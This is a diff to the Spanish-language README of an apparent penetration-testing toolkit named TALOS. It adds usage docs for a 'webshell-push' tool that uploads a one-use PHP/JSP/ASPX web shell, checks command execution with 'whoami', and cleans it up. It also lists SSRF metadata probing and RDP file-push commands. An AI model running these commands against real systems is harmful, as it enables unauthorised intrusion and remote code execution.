@@ -325,6 +325,25 @@ Cada respuesta queda con hash, estado, bytes y preview redactado; los tokens
 conocidos se sustituyen por `***REDACTED***` y los outliers se marcan contra una
 línea base. El JSON de salida también se imprime por stdout.
 
+## Web shell de un solo uso (`tools/webshell-push`)
+
+`tools/webshell-push` genera un web shell mínimo PHP, JSP o ASPX con un token
+aleatorio en un fichero `0600`, lo sube (multipart o PUT), verifica ejecución
+con una respuesta diferencial y, con `--cleanup`, lo elimina:
+
+```bash
+"$TALOS_ROOT/tools/webshell-push" --kind php \
+  --upload-url 'https://<host>/uploads/' --remote-name talos.php \
+  --token-file loot/secrets/webshell.token \
+  --verify-cmd whoami --cleanup --campaign "$PWD"
+```
+
+El token no se pasa por URL ni por `argv` y no se imprime; el comando de
+limpieza que devuelve lo lee del fichero `0600`. La verificación exige la
+marca `TALOS:` con el token correcto y su ausencia con un token erróneo. Es un
+paso temporal de cadena, no persistencia: usar `--cleanup` y registrar el
+artefacto en `FACTS.md`.
+
 ## Verificadores deterministas `scripts/proof_check.py`
 
 - `python3 scripts/proof_check.py ssti --campaign <caja> --url http://<IP>/ --param q [--engine jinja2]`
@@ -349,6 +368,7 @@ línea base. El JSON de salida también se imprime por stdout.
 | `rdp-push` | transferir un fichero a Windows por RDP headless con verificación SHA-256 | `"$TALOS_ROOT/tools/rdp-push" archivo --host <IP> --user <usuario> --password-file loot/secrets/C-001 --remote 'C:\ruta\archivo'` |
 | `chain_plan.py` | proponer cadenas de ataque durables sin tocar el estado | `python3 "$TALOS_ROOT/scripts/chain_plan.py" suggest "$PWD"` |
 | `ssrf-probe` | barrer metadata/loopback a través de un SSRF con evidencia redactada | `"$TALOS_ROOT/tools/ssrf-probe" --via 'https://<host>/fetch' --body-template '{"url":"{url}"}' --out notes/ssrf-probe.json` |
+| `webshell-push` | subir, verificar y limpiar un web shell PHP/JSP/ASPX de un solo uso | `"$TALOS_ROOT/tools/webshell-push" --kind php --upload-url 'https://<host>/uploads/' --remote-name talos.php --verify-cmd whoami --cleanup` |
 | `clean_room.py` | retest aislado con control negativo | `python3 "$TALOS_ROOT/scripts/clean_room.py" run --campaign . --spec notes/verify/spec.clean-room.json` |
 | `credentials.py` | alta/consulta de referencias y guardia anti-lockout | `python3 "$TALOS_ROOT/scripts/credentials.py" add --campaign . --from-file notes/secreto.txt --tipo password --principal usuario` |
 | `quarantine.py` | marcar/consultar artefactos sospechosos compartidos | `python3 "$TALOS_ROOT/scripts/quarantine.py" mark . notes/artefacto --reason "binario no confiable"` |
